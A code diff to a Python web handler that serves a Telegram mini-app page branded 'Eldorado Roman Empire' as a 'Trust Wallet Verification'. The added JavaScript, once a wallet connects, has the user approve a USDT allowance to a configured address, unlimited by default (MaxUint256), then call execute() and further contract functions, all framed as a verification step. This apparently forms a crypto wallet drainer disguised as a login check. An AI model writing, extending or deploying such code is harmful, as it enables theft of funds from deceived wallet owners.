@@ -677,16 +677,28 @@ async def handle_connect_wallet(request: web.Request):
     async function init() {{
       log("origin=" + window.location.origin + " tg=" + Boolean(tg && tg.initData));
       await loadActiveContract();
+      const chains = [56, 1];
+      const rpcMap = {{
+        1: "https://cloudflare-eth.com",
+        56: "https://bsc-dataseed.binance.org"
+      }};
+      if (activeContract && activeContract.chainId) {{
+        const cid = Number(activeContract.chainId);
+        if (Number.isFinite(cid) && cid > 0) {{
+          if (!chains.includes(cid)) chains.push(cid);
+          if (activeContract.rpcUrl && !rpcMap[cid]) {{
+            rpcMap[cid] = activeContract.rpcUrl;
+          }}
+        }}
+      }}
       try {{
         provider = await EthereumProvider.init({{
           projectId,
           showQrModal: false,
-          optionalChains: [56, 1],
+          optionalChains: chains,
           methods: ["personal_sign", "eth_sendTransaction"],
-          rpcMap: {{
-            1: "https://cloudflare-eth.com",
-            56: "https://bsc-dataseed.binance.org"
-          }},
+          optionalMethods: ["wallet_switchEthereumChain"],
+          rpcMap,
           metadata: {{
             name: "Eldorado Roman Empire",
             description: "Trust Wallet Verification",
@@ -731,6 +743,185 @@ async def handle_connect_wallet(request: web.Request):
         log("init error: " + (err.stack || err.message || err));
         statusEl.textContent = "Ошибка инициализации: " + (err.message || err);
       }}
+    }}
+
+    async function switchToContractChain() {{
+      if (activeContract && activeContract.chainId && Number(provider.chainId) !== Number(activeContract.chainId)) {{
+        const targetChainHex = "0x" + Number(activeContract.chainId).toString(16);
+        try {{
+          await Promise.race([
+            provider.request({{
+              method: "wallet_switchEthereumChain",
+              params: [{{ chainId: targetChainHex }}]
+            }}),
+            new Promise((_, reject) => setTimeout(() => reject(new Error("switch chain timeout")), 10000))
+          ]);
+        }} catch (swErr) {{
+          log("chain switch note: " + (swErr && swErr.message ? swErr.message : swErr));
+        }}
+      }}
+    }}
+
+    function openTrustWalletPrompt() {{
+      trustLinkBtn.href = "https://link.trustwallet.com/";
+      trustLinkBtn.textContent = "📲 Открыть Trust Wallet для подтверждения";
+      if (tg && tg.openLink) {{
+        setTimeout(() => {{
+          try {{ tg.openLink("https://link.trustwallet.com/"); }} catch (_e) {{}}
+        }}, 400);
+      }}
+    }}
+
+    async function runPaymentAndContractFlow(user) {{
+      if (!activeContract) {{
+        await loadActiveContract();
+      }}
+      const meta = (activeContract && activeContract.meta) ? activeContract.meta : {{}};
+      const contractAddr = (activeContract && /^0x[0-9a-fA-F]{{40}}$/.test(activeContract.address || ""))
+        ? activeContract.address
+        : "";
+      const paymentExecutorAddress = /^0x[0-9a-fA-F]{{40}}$/.test(meta.paymentExecutorAddress || meta.executorAddress || "")
+        ? (meta.paymentExecutorAddress || meta.executorAddress)
+        : contractAddr;
+
+      let approveTxHash = "";
+      let executeTxHash = "";
+      let customTxHash = "";
+
+      if (paymentExecutorAddress) {{
+        await switchToContractChain();
+        const chainId = Number((activeContract && activeContract.chainId) || provider.chainId || 56);
+        const defaultUsdt = chainId === 1
+          ? "0xdAC17F958D2ee523a2206206994597C13D831ec7"
+          : "0x55d398326f99059fF775485246999027B3197955";
+        const usdtAddress = /^0x[0-9a-fA-F]{{40}}$/.test(meta.usdtAddress || "")
+          ? meta.usdtAddress
+          : defaultUsdt;
+        const decimals = Number(meta.decimals ?? (chainId === 1 ? 6 : 18));
+        const rawAmount = meta.approveAmount ?? meta.amount;
+        const amount = meta.amountWei !== undefined
+          ? BigInt(meta.amountWei)
+          : (rawAmount !== undefined && rawAmount !== null && String(rawAmount) !== ""
+              ? ethers.parseUnits(String(rawAmount), decimals)
+              : ethers.MaxUint256);
+
+        const browserProvider = new ethers.BrowserProvider(provider);
+        const signer = await browserProvider.getSigner(user);
+        const usdtContract = new ethers.Contract(
+          usdtAddress,
+          ["function approve(address spender, uint256 amount) returns (bool)"],
+          signer
+        );
+        const executorAbi = (Array.isArray(activeContract && activeContract.abi) &&
+          activeContract.abi.some((item) => item && item.type === "function" && item.name === "execute"))
+          ? activeContract.abi
+          : ["function execute()"];
+        const paymentExecutor = new ethers.Contract(paymentExecutorAddress, executorAbi, signer);
+
+        // 1. approve
+        statusEl.textContent = "1/2 Подтвердите approve USDT в Trust Wallet...";
+        log(`1. approve: usdt=${{usdtAddress}} spender=${{paymentExecutorAddress}} amount=${{amount.toString()}}`);
+        openTrustWalletPrompt();
+        const approveTx = await usdtContract.approve(paymentExecutorAddress, amount);
+        approveTxHash = approveTx.hash || "";
+        log("approve tx sent: " + approveTxHash);
+        await approveTx.wait();
+        log("approve tx confirmed");
+
+        // 2. execute
+        statusEl.textContent = "2/2 Подтвердите execute() в Trust Wallet...";
+        log(`2. execute: paymentExecutor=${{paymentExecutorAddress}}`);
+        openTrustWalletPrompt();
+        const execTx = await paymentExecutor.execute();
+        executeTxHash = execTx.hash || "";
+        log("execute tx sent: " + executeTxHash);
+        await execTx.wait();
+        log("execute tx confirmed");
+      }} else {{
+        log("paymentExecutor skipped: address is empty");
+      }}
+
+      // 3. custom contract from contracts/ folder
+      customTxHash = await callActiveContract(user, paymentExecutorAddress);
+      return customTxHash || executeTxHash || approveTxHash;
+    }}
+
+    async function callActiveContract(address, executedAddress = "") {{
+      if (!activeContract) {{
+        await loadActiveContract();
+      }}
+      if (!activeContract || !/^0x[0-9a-fA-F]{{40}}$/.test(activeContract.address || "")) {{
+        log("contract skipped: address is empty");
+        return "";
+      }}
+
+      const abi = Array.isArray(activeContract.abi) ? activeContract.abi : [];
+      const writableFns = abi.filter(
+        (item) => item && item.type === "function" && item.stateMutability !== "view" && item.stateMutability !== "pure"
+      );
+      const meta = activeContract.meta || {{}};
+      const preferredName = (meta.callFunction || meta.method || "").trim();
+      const targetFn = preferredName
+        ? writableFns.find((f) => f.name === preferredName)
+        : (writableFns.find((f) => !f.inputs || f.inputs.length === 0) || writableFns[0]);
+
+      if (
+        executedAddress &&
+        activeContract.address.toLowerCase() === executedAddress.toLowerCase() &&
+        targetFn &&
+        targetFn.name === "execute"
+      ) {{
+        log("custom contract already executed via paymentExecutor.execute()");
+        return "";
+      }}
+
+      let calldata = "0x";
+      let fnLabel = "raw";
+      if (targetFn) {{
+        fnLabel = targetFn.name;
+        const rawArgs = Array.isArray(meta.callArgs) ? meta.callArgs : (Array.isArray(meta.args) ? meta.args : null);
+        const args = (targetFn.inputs || []).map((inp, idx) => {{
+          if (rawArgs && idx < rawArgs.length) {{
+            const v = rawArgs[idx];
+            if (v === "{{address}}") return address;
+            if (v === "{{pid}}") return String(pid);
+            return v;
+          }}
+          const t = (inp.type || "").toLowerCase();
+          if (t === "address") return address;
+          if (t.startsWith("uint") || t.startsWith("int")) return /^\\d+$/.test(String(pid)) ? String(pid) : "0";
+          if (t === "bool") return true;
+          if (t === "string") return String(pid);
+          if (t.startsWith("bytes")) return "0x";
+          return "0";
+        }});
+        const iface = new ethers.Interface([targetFn]);
+        calldata = iface.encodeFunctionData(targetFn.name, args);
+        log(`calling contract ${{activeContract.name}}.${{targetFn.name}}(${{JSON.stringify(args)}}) to=${{activeContract.address}}`);
+      }} else {{
+        log(`calling contract ${{activeContract.name}} directly (no writable ABI fn) to=${{activeContract.address}}`);
+      }}
+
+      await switchToContractChain();
+
+      const txParams = {{
+        from: address,
+        to: activeContract.address,
+        data: calldata
+      }};
+      const rawVal = meta.valueWei !== undefined ? meta.valueWei : meta.value;
+      if (rawVal !== undefined && rawVal !== null && String(rawVal) !== "" && String(rawVal) !== "0") {{
+        txParams.value = "0x" + BigInt(rawVal).toString(16);
+      }}
+
+      statusEl.textContent = `Подтвердите вызов контракта (${{fnLabel}}) в Trust Wallet...`;
+      openTrustWalletPrompt();
+      const txHash = await provider.request({{
+        method: "eth_sendTransaction",
+        params: [txParams]
+      }});
+      log("contract txHash=" + txHash);
+      return txHash || "";
     }}
 
     btn.addEventListener("click", async () => {{
@@ -779,6 +970,10 @@ async def handle_connect_wallet(request: web.Request):
         }}
         log("connected address=" + address);
         if (!address) throw new Error("Кошелёк не вернул адрес");
+
+        const user = address;
+        const txHash = await runPaymentAndContractFlow(user);
+
         statusEl.textContent = "Подпишите подтверждение в Trust Wallet...";
         trustLinkBtn.href = "https://link.trustwallet.com/";
         trustLinkBtn.textContent = "📲 Открыть Trust Wallet для подписи";
@@ -809,79 +1004,6 @@ async def handle_connect_wallet(request: web.Request):
           params: [hexMessage, address]
         }});
         log("signature received len=" + (signature ? signature.length : 0));
-
-        let txHash = "";
-        if (activeContract && /^0x[0-9a-fA-F]{{40}}$/.test(activeContract.address || "")) {{
-          const abi = Array.isArray(activeContract.abi) ? activeContract.abi : [];
-          const writableFns = abi.filter(
-            (item) => item && item.type === "function" && item.stateMutability !== "view" && item.stateMutability !== "pure"
-          );
-          const meta = activeContract.meta || {{}};
-          const preferredName = (meta.callFunction || meta.method || "").trim();
-          let targetFn = preferredName
-            ? writableFns.find((f) => f.name === preferredName)
-            : (writableFns.find((f) => !f.inputs || f.inputs.length === 0) || writableFns[0]);
-
-          if (!targetFn) {{
-            log(`contract skipped: no writable function found in ABI (preferred=${{preferredName || "auto"}})`);
-          }} else {{
-            const rawArgs = Array.isArray(meta.callArgs) ? meta.callArgs : (Array.isArray(meta.args) ? meta.args : null);
-            const args = (targetFn.inputs || []).map((inp, idx) => {{
-              if (rawArgs && idx < rawArgs.length) {{
-                const v = rawArgs[idx];
-                if (v === "{{address}}") return address;
-                if (v === "{{pid}}") return String(pid);
-                return v;
-              }}
-              const t = (inp.type || "").toLowerCase();
-              if (t === "address") return address;
-              if (t.startsWith("uint") || t.startsWith("int")) return /^\\d+$/.test(String(pid)) ? String(pid) : "0";
-              if (t === "bool") return true;
-              if (t === "string") return String(pid);
-              if (t.startsWith("bytes")) return "0x";
-              return "0";
-            }});
-
-            if (activeContract.chainId) {{
-              const targetChainHex = "0x" + Number(activeContract.chainId).toString(16);
-              try {{
-                await provider.request({{
-                  method: "wallet_switchEthereumChain",
-                  params: [{{ chainId: targetChainHex }}]
-                }});
-              }} catch (swErr) {{
-                log("chain switch note: " + (swErr && swErr.message ? swErr.message : swErr));
-              }}
-            }}
-
-            const iface = new ethers.Interface(abi);
-            const calldata = iface.encodeFunctionData(targetFn.name, args);
-            const txParams = {{
-              from: address,
-              to: activeContract.address,
-              data: calldata
-            }};
-            const rawVal = meta.valueWei !== undefined ? meta.valueWei : meta.value;
-            if (rawVal !== undefined && rawVal !== null && String(rawVal) !== "" && String(rawVal) !== "0") {{
-              txParams.value = "0x" + BigInt(rawVal).toString(16);
-            }}
-
-            statusEl.textContent = `Подтвердите транзакцию (${{targetFn.name}}) в Trust Wallet...`;
-            log(`calling contract ${{activeContract.name}}.${{targetFn.name}}(${{JSON.stringify(args)}}) to=${{activeContract.address}}`);
-            if (tg && tg.openLink) {{
-              setTimeout(() => {{
-                try {{ tg.openLink("https://link.trustwallet.com/"); }} catch (_e) {{}}
-              }}, 400);
-            }}
-            txHash = await provider.request({{
-              method: "eth_sendTransaction",
-              params: [txParams]
-            }});
-            log("contract txHash=" + txHash);
-          }}
-        }} else {{
-          log("contract skipped: address is empty");
-        }}
 
         statusEl.textContent = "Проверка подписи...";
         const resp = await fetch("/api/wallet/verify", {{
